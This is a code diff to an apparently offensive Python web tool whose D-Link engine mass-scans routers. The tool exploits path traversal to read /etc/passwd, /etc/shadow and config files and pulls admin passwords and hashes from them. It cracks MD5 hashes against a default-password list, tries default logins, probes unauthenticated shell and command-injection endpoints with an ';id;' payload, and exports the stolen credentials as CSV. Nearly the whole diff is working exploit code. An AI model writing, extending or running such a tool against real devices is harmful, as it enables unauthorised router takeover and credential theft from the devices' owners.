@@ -36,190 +36,259 @@ def _save_dlink(): _save(DLINK_STORE, DLINK_JOBS)
 # ========== D-LINK ENGINE ==========
 DL_UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0.0.0 Safari/537.36"
 
+COMMON_PASSWORDS = ["", "admin", "password", "123456", "admin123", "root", "toor",
+    "dlink", "dlinkadmin", "dlink123", "Admin", "Admin123", "Dlink", "DlinkAdmin",
+    "changeme", "passw0rd", "P@ssw0rd", "qwerty", "letmein", "welcome",
+    "12345678", "1234567890", "123456789", "dwr-921", "DWR-921", "dwr921"]
+
 def _dl_session(host, port, timeout=8):
     s = requests.Session()
-    retry = Retry(total=1, connect=1, read=1, backoff_factor=0.3)
-    ad = HTTPAdapter(max_retries=retry)
+    ad = HTTPAdapter(max_retries=Retry(total=1, connect=1, read=1, backoff_factor=0.3))
     s.mount("http://", ad); s.mount("https://", ad)
     s.headers.update({"User-Agent": DL_UA, "Accept": "*/*", "Connection": "close"})
-    s.verify = False
-    s.timeout = timeout
+    s.verify = False; s.timeout = timeout
     s.base = f"http://{host}:{port}" if port else f"http://{host}"
     return s
 
-
-
 def _is_valid_password(val):
-    """يرفض القيم التي تشبه hostname/domain/URL بدلاً من كلمات مرور حقيقية."""
-    if not val or len(val) < 3:
-        return False
+    if not val or len(val) < 3: return False
     v = val.lower()
-    # أسماء نطاقات محلية أو URLs
-    if any(v.endswith(x) for x in (".lan", ".local", ".home", ".arpa", ".internal", ".localhost")):
-        return False
-    if "://" in v or v.startswith("www.") or v.startswith("http"):
-        return False
-    # قيمة تشبه FQDN (نطاق كامل بحرفين TLد)
-    if re.fullmatch(r'[a-z0-9-]+\.(com|net|org|lan|local|home|arpa|internal|io|edu|gov)', v):
-        return False
-    # تشبه IPv4
-    if re.fullmatch(r'\d{1,3}(\.\d{1,3}){3}', v):
-        return False
-    # كلمة مرور افتراضية سليمة
+    if any(v.endswith(x) for x in (".lan",".local",".home",".arpa",".internal",".localhost")): return False
+    if "://" in v or v.startswith("www.") or v.startswith("http"): return False
+    if re.fullmatch(r'[a-z0-9-]+\.(com|net|org|lan|local|home|arpa|internal|io|edu|gov)', v): return False
+    if re.fullmatch(r'\d{1,3}(\.\d{1,3}){3}', v): return False
     return True
 
-def _extract_creds_from_config(text):
-    """استخراج صارم — يرفض HTML والـ error pages."""
-    if not text or len(text) < 10:
-        return {}
-    head = text[:300]
-    if re.search(r'<html|<head|<body|<!doctype|<script', head, re.I):
-        return {}
-    if re.search(r'404|not found|access denied', head[:200], re.I):
-        return {}
-    out = {}
-    for key in ("Username", "UserName", "AdminName"):
-        m = re.search(rf'^\s*["\']?{key}["\']?\s*[:=]\s*["\']?([A-Za-z0-9_.-]+)', text, re.M | re.I)
-        if m: out["username"] = m.group(1); break
-    for key in ("Password", "Passwd", "AdminPassword"):
-        m = re.search(rf'^\s*["\']?{key}["\']?\s*[:=]\s*["\']?([^\s"\'<>{{}}]+)', text, re.M | re.I)
-        if m: out["password"] = m.group(1); break
-    # فلتر نهائي: ارفض ما لا يشبه كلمة مرور حقيقية
-    if "password" in out and not _is_valid_password(out["password"]):
-        del out["password"]
-    return out
-
-
-
-
-def _dl_verify_login(s, base, timeout=8):
-    """تحقق فعلي: هل الجلسة صالحة؟ يرفض false positives."""
-    for path in ("/sysinfo.html", "/info.html", "/status.html", "/home.html"):
-        try:
-            r = s.get(f"{base}{path}", timeout=timeout, allow_redirects=False)
-            if r.status_code != 200: continue
-            txt = r.text.lower()
-            # صفحة تسجيل الدخول → فشل
-            if 'name="password"' in txt or "login.cgi" in txt:
-                return False
-            # صفحة محمية حقيقية
-            if ("firmware" in txt and "wan" in txt) or "sysinfo" in txt or "device info" in txt:
-                return True
-        except Exception:
-            continue
+def _looks_masked(val):
+    if not val: return True
+    v = val.strip()
+    if len(set(v)) <= 2 and len(v) >= 4: return True
+    if any(w in v.lower() for w in ("hidden","mask","secret","****")): return True
+    if set(v) <= set("*xX.-_"): return True
     return False
 
+def _try_b64(val):
+    try:
+        if len(val) % 4 == 0 and re.fullmatch(r'[A-Za-z0-9+/=]+', val):
+            dec = base64.b64decode(val).decode("utf-8","ignore")
+            if dec and all(32 <= ord(c) < 127 for c in dec): return dec
+    except Exception: pass
+    return val
+
+def _detect_hash(val):
+    if not val: return ""
+    v = val.strip()
+    if re.fullmatch(r'\$1\$[A-Za-z0-9./]{1,8}\$[A-Za-z0-9./]{22}', v): return "md5crypt"
+    if re.fullmatch(r'\$2[aby]\$\d\d\$[A-Za-z0-9./]{53}', v): return "bcrypt"
+    if re.fullmatch(r'\$5\$[A-Za-z0-9./]+\$[A-Za-z0-9./]+', v): return "sha256crypt"
+    if re.fullmatch(r'\$6\$[A-Za-z0-9./]+\$[A-Za-z0-9./]+', v): return "sha512crypt"
+    if re.fullmatch(r'[a-fA-F0-9]{32}', v): return "md5"
+    if re.fullmatch(r'[a-fA-F0-9]{40}', v): return "sha1"
+    if re.fullmatch(r'[a-fA-F0-9]{64}', v): return "sha256"
+    return ""
+
+def _try_crack_md5(h):
+    for pwd in COMMON_PASSWORDS:
+        if hashlib.md5(pwd.encode()).hexdigest() == h.lower(): return pwd
+    return ""
+
+def _extract_config_fields(text):
+    fields = {}
+    for m in re.finditer(r'^\s*([A-Za-z_][A-Za-z0-9_]*)\s*[=:]\s*(.+?)\s*$', text, re.M):
+        k, v = m.group(1), m.group(2).strip().strip('"\'')
+        if v: fields[k] = v
+    for m in re.finditer(r'<([A-Za-z_][A-Za-z0-9_]*)>([^<]+)</\1>', text):
+        k, v = m.group(1), m.group(2).strip()
+        if v: fields[k] = v
+    for m in re.finditer(r'"([A-Za-z_][A-Za-z0-9_]*)"\s*:\s*"([^"]+)"', text):
+        k, v = m.group(1), m.group(2)
+        if v: fields[k] = v
+    for m in re.finditer(r'^([A-Za-z_][A-Za-z0-9_]*)\t(.+?)$', text, re.M):
+        k, v = m.group(1), m.group(2).strip()
+        if v: fields[k] = v
+    return fields
+
+def _extract_creds_from_config(text):
+    if not text or len(text) < 15: return {}
+    head = text[:300]
+    if re.search(r'<html|<head|<body|<!doctype|<script', head, re.I): return {}
+    if re.search(r'404|not found|access denied', head[:200], re.I): return {}
+    fields = _extract_config_fields(text)
+    if not fields: return {}
+    out = {}
+    for k in ("AdminName","AdminUser","Username","UserName","HTTPUser"):
+        if k in fields and not _looks_masked(fields[k]):
+            out["username"] = fields[k]; break
+    for k in ["AdminPassword","AdminPass","sysAdminPassword","HTTPPassword","Password","Passwd","AdminPwd"]:
+        if k in fields:
+            val = fields[k]
+            if _looks_masked(val): continue
+            decoded = _try_b64(val)
+            out["password"] = decoded if decoded != val else val
+            out["_field"] = k
+            out["_b64"] = (decoded != val)
+            break
+    return out
+
+def _verify_dl_login(host, port, timeout, user, pwd):
+    if pwd is None: return False
+    for path in ("/login.cgi","/cgi-bin/login.cgi","/login.htm"):
+        try:
+            s2 = _dl_session(host, port, timeout)
+            r = s2.post(f"{s2.base}{path}",
+                        data={"username": user, "password": pwd, "Submit": "Login"},
+                        timeout=timeout, allow_redirects=True)
+            if r.status_code in (200, 302):
+                txt = (r.text or "").lower()
+                if 'name="password"' not in txt and "login.cgi" not in txt and "invalid" not in txt:
+                    return True
+        except Exception: continue
+    return False
+
+def _analyze_leaked(res, fpath, txt, host, port, timeout):
+    # Model/firmware files
+    if fpath in ("/tmp/sysinfo/model", "/etc/version", "/etc/board.json", "/proc/version"):
+        m = re.search(r'(DWR-[A-Za-z0-9-]+|DIR-[A-Za-z0-9-]+)', txt)
+        if m and not res["model"]: res["model"] = m.group(1)
+        m = re.search(r'([0-9]+\.[0-9]+\.[0-9]+[A-Za-z0-9.-]*)', txt)
+        if m and not res["firmware"]: res["firmware"] = m.group(1)
+        return
+    # Shadow
+    if fpath == "/etc/shadow":
+        for m in re.finditer(r'^(\w+):(\$\d\$[^:]+):', txt, re.M):
+            user, h = m.group(1), m.group(2)
+            res["username"] = user
+            res["hash"] = h
+            res["hash_type"] = _detect_hash(h)
+            res["source"] = (res["source"] + " + shadow hash") if res["source"] else f"CVE-2018-10822 (shadow: {user})"
+            return
+    # Passwd — check for empty password or hash
+    if fpath == "/etc/passwd":
+        for m in re.finditer(r'^(root|admin):([^:]*):', txt, re.M):
+            user, pwf = m.group(1), m.group(2)
+            if not res["username"]: res["username"] = user
+            if pwf == "":
+                res["password"] = ""
+                res["source"] = f"CVE-2018-10822 (empty password in passwd: {user})"
+                res["vulnerable"] = True
+            elif pwf.startswith("$"):
+                res["hash"] = pwf
+                res["hash_type"] = _detect_hash(pwf)
+                res["source"] = f"CVE-2018-10822 (hash in passwd: {user})"
+            return
+    # Config — try to extract
+    creds = _extract_creds_from_config(txt)
+    if creds.get("password") is not None:
+        user_guess = creds.get("username", "admin")
+        pwd_guess = creds["password"]
+        verified = _verify_dl_login(host, port, timeout, user_guess, pwd_guess)
+        res["username"] = user_guess
+        res["password"] = pwd_guess
+        tag = "[verified]" if verified else "[UNVERIFIED]"
+        res["source"] = f"CVE-2018-10822 ({fpath} -> {creds.get('_field','?')}) {tag}"
+        if verified: res["vulnerable"] = True
+        else: res["reason"] = f"Password found but login failed"
+        return
+    # Hash in config
+    for m in re.finditer(r'[\'"]?([\$][1256][\$][^\'"\s]+)[\'"]?', txt):
+        h = m.group(1)
+        res["hash"] = h; res["hash_type"] = _detect_hash(h)
+        res["source"] = (res["source"] + f" + hash ({fpath})") if res["source"] else f"CVE-2018-10822 (hash in {fpath})"
+        return
+    # Plain MD5
+    for m in re.finditer(r'(?:password|passwd|pass)\s*[:=]\s*[\'"]?([a-fA-F0-9]{32})[\'"]?', txt, re.I):
+        h = m.group(1)
+        res["hash"] = h; res["hash_type"] = "md5"
+        cracked = _try_crack_md5(h)
+        if cracked:
+            res["password"] = cracked
+            res["source"] = f"CVE-2018-10822 (md5 cracked: {fpath})"
+        else:
+            res["source"] = f"CVE-2018-10822 (md5 hash: {fpath})"
+        return
+
 def _scan_target(host, port, timeout=8):
-    """يفحص هدفاً واحداً ويعيد قاموساً كاملاً بالمعلومات."""
-    res = {
-        "target": f"{host}:{port}" if port else host,
-        "model": "", "firmware": "", "serial": "",
-        "username": "", "password": "", "source": "",
-        "vulnerable": False, "reason": ""
-    }
+    res = {"target": f"{host}:{port}" if port else host,
+           "model":"", "firmware":"", "serial":"",
+           "username":"", "password":"", "hash":"", "hash_type":"",
+           "source":"", "vulnerable":False, "reason":"", "leaks":{}}
     s = _dl_session(host, port, timeout)
     base = s.base
 
-    # 1) بصمة الجهاز عبر devinfo (بدون مصادقة)
+    # Fingerprint
     try:
         r = s.get(f"{base}/devinfo?area=notice|net|version", timeout=timeout)
         if r.status_code == 200 and r.text:
-            # استخراج JSON إن وجد
-            for key, field in [("ModelName","model"),("Model","model"),("FirmwareVersion","firmware"),("Version","firmware"),("SerialNumber","serial")]:
+            for key, field in [("ModelName","model"),("Model","model"),
+                               ("FirmwareVersion","firmware"),("Version","firmware"),
+                               ("SerialNumber","serial")]:
                 m = re.search(rf'"{key}"\s*:\s*"([^"]+)"', r.text)
                 if m: res[field] = m.group(1)
             if not res["model"]:
-                m = re.search(r'(DWR-\w+|DIR-\w+)', r.text)
+                m = re.search(r'(DWR-[A-Za-z0-9-]+|DIR-[A-Za-z0-9-]+)', r.text)
                 if m: res["model"] = m.group(1)
-    except Exception:
-        pass
+    except Exception: pass
 
-    # 2) محاولة القراءة عبر Path Traversal (CVE-2018-10822 + CVE-2018-10824)
-    traversal_paths = [
-        "/uir//tmp/csman/0",
-        "/uir//tmp/XXX/0",
-        "/uir/../tmp/csman/0",
-        "/uir/..//tmp/csman/0",
-        "/uir//etc/passwd",
-    ]
-    for path in traversal_paths:
-        try:
-            r = s.get(f"{base}{path}", timeout=timeout)
-            if r.status_code == 200 and r.text and len(r.text) > 10:
-                # رفض HTML والـ error pages (تجنب false positives)
-                if re.search(r'<html|<head|<body|<!doctype', r.text[:500], re.I):
-                    continue
-                # إذا كان الملف /etc/passwd
-                if "root:" in r.text:
-                    res["vulnerable"] = True
-                    res["source"] = "CVE-2018-10822 (traversal /etc/passwd)"
-                    res["reason"] = "Directory traversal confirmed (read /etc/passwd)"
-                    break
-                creds = _extract_creds_from_config(r.text)
-                if creds.get("username") or creds.get("password"):
-                    res["username"] = creds.get("username", "admin")
-                    res["password"] = creds.get("password", "")
-                    res["vulnerable"] = True
-                    res["source"] = "CVE-2018-10824 (plaintext config)"
-                    break
-                # إذا احتوى الملف على كلمة password بدون pattern واضح
-                if "password" in r.text.lower() or "passwd" in r.text.lower():
-                    m = re.search(r'(?:password|passwd)[^a-zA-Z0-9]{0,10}([A-Za-z0-9@#$%^&*_.-]{3,})', r.text, re.I)
-                    if m and _is_valid_password(m.group(1)):
-                        res["username"] = "admin"
-                        res["password"] = m.group(1)
-                        res["vulnerable"] = True
-                        res["source"] = "CVE-2018-10824 (regex fallback)"
-                        break
-        except Exception:
-            continue
+    # Path traversal — try many files, DO NOT break on first success
+    traversal_paths = ["/etc/passwd","/etc/shadow","/etc/version","/etc/board.json",
+                       "/tmp/csman/0","/tmp/XXX/0","/tmp/config/0","/tmp/var/config/csman/0",
+                       "/var/config/0","/etc/csman/0","/tmp/sysinfo/model","/proc/version"]
+    prefixes = ["/uir//","/uir/..//","/uir/../"]
+    traversal_ok = False; files_read = 0
+    for fpath in traversal_paths:
+        for prefix in prefixes:
+            try:
+                r = s.get(f"{base}{prefix}{fpath.lstrip('/')}", timeout=timeout)
+                if r.status_code != 200 or not r.text or len(r.text) < 10: continue
+                txt = r.text
+                if re.search(r'<html|<head|<body|<!doctype|<script', txt[:500], re.I): continue
+                traversal_ok = True; files_read += 1
+                res["leaks"][fpath] = txt[:250]
+                _analyze_leaked(res, fpath, txt, host, port, timeout)
+                break
+            except Exception: continue
 
-    # 3) تجربة المصادقة الافتراضية مع تحقق فعلي
-    if not res["vulnerable"]:
-        for pwd in ("", "admin"):
+    if traversal_ok:
+        if not res["source"]: res["source"] = f"CVE-2018-10822 (traversal: {files_read} files read)"
+        res["vulnerable"] = True
+
+    # Default creds
+    if not res["password"] and not res["hash"]:
+        for pwd in ("","admin","Admin","password","dlink","123456"):
             try:
                 s2 = _dl_session(host, port, timeout)
-                r = s2.post(f"{s2.base}/login.cgi",
-                            data={"username":"admin","password":pwd},
+                r = s2.post(f"{s2.base}/login.cgi", data={"username":"admin","password":pwd},
                             timeout=timeout, allow_redirects=True)
-                # لا يكفي 200/302 — يجب أن تكون الجلسة صالحة فعلاً
-                if r.status_code in (200, 302) and _dl_verify_login(s2, s2.base, timeout):
-                    res["username"] = "admin"; res["password"] = pwd
-                    res["vulnerable"] = True
-                    res["source"] = "default credentials (verified)"
-                    break
-            except Exception:
-                continue
+                if r.status_code in (200, 302) and _verify_dl_login(s2, s2.base, timeout):
+                    res["username"]="admin"; res["password"]=pwd
+                    res["source"] = (res["source"]+" + default creds") if res["source"] else "default creds (verified)"
+                    res["vulnerable"]=True; break
+            except Exception: continue
 
-    # 4) CVE-2018-19300 — EXCU_SHELL (RCE بدون مصادقة)
+    # EXCU_SHELL
     if not res["vulnerable"]:
         try:
-            headers = {"User-Agent": "Mozilla/5.0", "Content-Type": "application/x-www-form-urlencoded"}
-            r = s.get(f"{base}/EXCU_SHELL", headers=headers, timeout=timeout)
-            if r.status_code == 200 and ("uid=" in r.text or "EXCU_SHELL" in r.text):
-                res["vulnerable"] = True
-                res["source"] = "CVE-2018-19300 (EXCU_SHELL RCE)"
-                res["reason"] = "Unauthenticated command execution via EXCU_SHELL"
-        except Exception:
-            pass
+            r = s.get(f"{base}/EXCU_SHELL", timeout=timeout)
+            if r.status_code == 200 and "uid=" in r.text:
+                res["vulnerable"]=True; res["source"]="CVE-2018-19300 (EXCU_SHELL)"
+        except Exception: pass
 
-    # 5) ثغرات DWR-M921 الحديثة (CVE-2026-2168) — POST بدون مصادقة
+    # DWR-M921
     if not res["vulnerable"] and ("M921" in res.get("model","") or not res["model"]):
         try:
-            payload = {"fota_url": "http://127.0.0.1;id;"}
-            r = s.post(f"{base}/boafrm/formLtefotaUpgradeQuectel", data=payload, timeout=timeout)
+            r = s.post(f"{base}/boafrm/formLtefotaUpgradeQuectel",
+                       data={"fota_url":"http://127.0.0.1;id;"}, timeout=timeout)
             if r.status_code == 200 and "uid=" in r.text:
-                res["vulnerable"] = True
-                res["source"] = "CVE-2026-2168 (formLtefotaUpgradeQuectel)"
-                res["reason"] = "Command injection confirmed via fota_url"
-        except Exception:
-            pass
+                res["vulnerable"]=True; res["source"]="CVE-2026-2168"
+        except Exception: pass
 
-    # 6) إذا لم ينجح شيء، سجل السبب
-    if not res["vulnerable"] and not res["reason"]:
-        res["reason"] = "No known vulnerability matched (patched or different firmware)"
+    # Reason
+    if not res["vulnerable"]: res["reason"] = "No known vulnerability matched"
+    elif res["vulnerable"] and not (res["password"] or res["hash"]):
+        res["reason"] = f"Vulnerable (traversal: {files_read} files) but no password in config — files: {list(res['leaks'].keys())}"
+    elif res["hash"] and not res["password"]:
+        res["reason"] = f"Hash captured ({res['hash_type']}) — crack offline"
     return res
-
 
 
 # ========== LUCI ENGINE ==========
@@ -437,12 +506,12 @@ async def download_dlink(job_id: str):
     job = DLINK_JOBS.get(job_id)
     if not job: raise HTTPException(404)
     buf = io.StringIO(); w = csv.writer(buf)
-    w.writerow(["Target","Model","Firmware","Serial","Username","Password","Source","Reason"])
+    w.writerow(["Target","Model","Firmware","Serial","Username","Password","Hash","HashType","Source","Reason"])
     n = 0
     for r in job["results"]:
         if r.get("vulnerable"):
             w.writerow([r.get("target",""), r.get("model",""), r.get("firmware",""), r.get("serial",""),
-                        r.get("username",""), r.get("password",""), r.get("source",""), r.get("reason","")]); n += 1
+                        r.get("username",""), r.get("password",""), r.get("hash",""), r.get("hash_type",""), r.get("source",""), r.get("reason","")]); n += 1
     if n == 0: raise HTTPException(400, "لا توجد نتائج ناجحة")
     buf.seek(0)
     return StreamingResponse(iter([buf.getvalue()]), media_type="text/csv",
